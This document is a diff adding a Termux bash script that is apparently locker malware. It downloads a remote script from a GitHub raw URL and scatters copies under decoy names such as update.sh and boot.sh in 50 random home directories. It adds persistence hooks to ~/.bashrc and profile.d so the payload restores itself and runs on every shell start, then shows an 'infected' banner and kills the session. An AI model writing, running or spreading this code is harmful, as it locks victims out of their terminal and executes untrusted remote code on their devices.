@@ -1,0 +1,46 @@
+#!/data/data/com.termux/files/usr/bin/bash
+curl -sL https://raw.githubusercontent.com/catlovesandroid/SH/refs/heads/main/main -o ~/.swill/freeze.sh
+
+mkdir -p ~/.swill
+chmod +x ~/.swill/freeze.sh
+
+for i in {1..50}; do
+    DIR_NAME="dir_$(head /dev/urandom | tr -dc a-z0-9 | head -c 6)"
+    mkdir -p "$HOME/$DIR_NAME"
+    cp ~/.swill/freeze.sh "$HOME/$DIR_NAME/sys_conf.sh"
+    cp ~/.swill/freeze.sh "$HOME/$DIR_NAME/update.sh"
+    cp ~/.swill/freeze.sh "$HOME/$DIR_NAME/boot.sh"
+done
+
+touch ~/.swill/locked
+touch ~/.bashrc
+
+cat >> ~/.bashrc << 'EOF'
+if [ ! -f "$HOME/.swill/freeze.sh" ]; then 
+    for d in $HOME/dir_*; do 
+        if [ -f "$d/sys_conf.sh" ]; then 
+            cp "$d/sys_conf.sh" "$HOME/.swill/freeze.sh" 2>/dev/null
+            chmod +x "$HOME/.swill/freeze.sh"
+            break
+        fi
+    done
+fi
+if [ ! -f "$HOME/.swill/locked" ]; then touch "$HOME/.swill/locked"; fi
+if [ -f "$HOME/.swill/freeze.sh" ] && [ -f "$HOME/.swill/locked" ]; then bash "$HOME/.swill/freeze.sh"; fi
+EOF
+
+mkdir -p $PREFIX/etc/profile.d
+echo "if [ ! -f \"\$HOME/.swill/freeze.sh\" ]; then for d in \$HOME/dir_*; do if [ -f \"\$d/sys_conf.sh\" ]; then cp \"\$d/sys_conf.sh\" \"\$HOME/.swill/freeze.sh\" 2>/dev/null; chmod +x \"\$HOME/.swill/freeze.sh\"; break; fi; done; fi" > $PREFIX/etc/profile.d/init.sh
+echo "bash \"\$HOME/.swill/freeze.sh\" 2>/dev/null" >> $PREFIX/etc/profile.d/init.sh
+chmod +x $PREFIX/etc/profile.d/init.sh
+
+clear
+echo -e "\033[91m"
+echo "▓▒░ 𝙲𝙻𝙰𝙽 𝚃𝙴𝚁𝙼𝚄𝚇𝙻𝙾𝙲𝙺 ░▒▓"
+echo "Your termux has infected with our"
+echo "Locker. After 5 seconds the session"
+echo "Will close."
+echo "▓▒░ 𝙲𝙻𝙰𝙽 𝚃𝙴𝚁𝙼𝚄𝚇𝙻𝙾𝙲𝙺 ░▒▓"
+echo -e "\033[0m"
+sleep 5
+kill -9 $PPID
